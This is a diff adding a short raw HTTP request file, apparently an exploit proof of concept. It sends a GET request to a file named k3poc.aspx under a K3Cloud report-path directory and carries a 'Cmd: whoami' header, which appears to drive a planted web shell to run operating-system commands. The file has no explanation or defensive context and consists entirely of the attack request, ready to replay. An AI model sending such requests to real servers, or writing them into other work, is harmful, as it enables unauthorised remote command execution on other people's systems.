@@ -1,0 +1,6 @@
+GET /k3cloud/RptTimingFilePath/k3poc.aspx HTTP/1.1
+Host: 127.0.0.1
+User-Agent: Mozilla/5.0
+Cmd: whoami
+Connection: close
+
